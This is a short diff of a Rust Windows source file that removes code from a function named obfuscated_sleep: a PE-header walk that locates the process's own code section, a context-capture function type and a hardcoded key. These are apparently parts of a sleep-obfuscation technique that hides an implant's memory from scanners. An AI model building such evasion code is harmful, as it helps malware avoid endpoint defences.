@@ -20,16 +20,7 @@ use windows::Win32::{
     },
 };
 
-#[cfg(windows)]
-#[repr(C)]
-struct UString {
-    length: u32,
-    maximum_length: u32,
-    buffer: *mut c_void,
-}
 
-#[cfg(windows)]
-type RtlCaptureContextFn = unsafe extern "system" fn(*mut CONTEXT);
 
 #[cfg(windows)]
 pub fn obfuscated_sleep(duration: Duration) {
@@ -79,42 +70,7 @@ pub fn obfuscated_sleep(duration: Duration) {
 
 
         
-        let image_base = GetModuleHandleA(windows::core::PCSTR::null()).unwrap().0 as *mut u8;
-        let dos_header = &*(image_base as *const windows::Win32::System::SystemServices::IMAGE_DOS_HEADER);
-        let nt_headers = &*(image_base.offset(dos_header.e_lfanew as isize) as *const windows::Win32::System::Diagnostics::Debug::IMAGE_NT_HEADERS64);
-        let image_size = nt_headers.OptionalHeader.SizeOfImage;
 
-        let optional_header_offset = 24; // Signature (4) + FileHeader (20)
-        let section_header_ptr = (nt_headers as *const _ as *const u8)
-            .add(optional_header_offset)
-            .add(nt_headers.FileHeader.SizeOfOptionalHeader as usize) as *const windows::Win32::System::Diagnostics::Debug::IMAGE_SECTION_HEADER;
-            
-        let mut text_rva: u32 = 0;
-        let mut text_size: u32 = 0;
-        
-        let obfuscated_sleep_addr = obfuscated_sleep as *const () as usize;
-        let image_base_usize = image_base as usize;
-        let target_rva = (obfuscated_sleep_addr - image_base_usize) as u32;
-        
-        for i in 0..nt_headers.FileHeader.NumberOfSections {
-            let section = &*section_header_ptr.offset(i as isize);
-            let start = section.VirtualAddress;
-            let end = start + section.Misc.VirtualSize;
-            
-            if target_rva >= start && target_rva < end {
-                text_rva = section.VirtualAddress;
-                text_size = section.Misc.VirtualSize;
-                break;
-            }
-        }
-        
-        if text_size == 0 {
-            // Fallback if not found (should never happen)
-            text_rva = 0x1000;
-            text_size = image_size - 0x1000;
-        }
-
-        let _key = b"Secr3tK3y123";
         
         // We need an event to wait on
         // ---------------------------------------------------------
